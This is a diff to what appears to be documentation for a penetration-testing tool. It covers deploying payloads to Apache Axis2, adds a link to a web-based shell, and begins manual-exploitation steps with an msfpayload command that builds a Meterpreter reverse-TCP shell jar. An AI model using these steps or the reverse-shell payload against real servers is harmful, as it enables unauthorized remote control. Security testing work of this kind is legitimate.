@@ -24,6 +24,8 @@ To deploy and invoke:
 
 The service_upload deployer uses the Axis2 web interface to upload a payload. Axis2 also supports a REST interface for deployment.
 
+If you would prefer to use a connectionless, web-based shell, check out [rpcshell](https://github.com/hatRiot/rpcshell).
+
 ####Manually Exploiting the Admin Interface
 1. Generate a payload. This is most easily accomplished using clusterd as described above. Msfpayload does not natively support generation of payloads that are compatible with Axis2. If you prefer to generate a custom payload, consider reviewing the source in clusterd's generate_payload.py. Basically this is what happens:
 *msfpayload java/meterpreter/reverse_tcp LHOST=localhost LPORT=4444 R > shell.jar
